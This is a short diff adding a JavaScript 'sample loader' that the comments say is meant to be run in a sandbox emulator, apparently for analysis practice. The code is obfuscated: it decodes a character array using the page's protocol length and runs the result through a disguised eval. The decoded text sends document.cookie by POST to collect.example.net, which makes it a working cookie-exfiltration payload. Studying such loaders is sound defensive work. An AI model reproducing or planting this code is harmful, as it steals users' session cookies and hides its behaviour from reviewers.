@@ -1,0 +1,10 @@
+// Sample: a loader keyed to the page it runs on. Nothing here is constant, so reading it is not enough.
+// Press Emulate to run it in the sandbox and see what it builds.
+(function () {
+  var shift = location.protocol.length; // 6 on an https page
+  var packed = [108,107,122,105,110,46,45,110,122,122,118,121,64,53,53,105,117,114,114,107,105,122,52,107,126,103,115,118,114,107,52,116,107,122,53,113,45,50,129,115,107,122,110,117,106,64,45,86,85,89,90,45,50,104,117,106,127,64,106,117,105,123,115,107,116,122,52,105,117,117,113,111,107,131,47];
+  var text = '';
+  for (var i = 0; i < packed.length; i++) text += String.fromCharCode(packed[i] - shift);
+  var run = window['ev' + 'al'];
+  run(text);
+})();
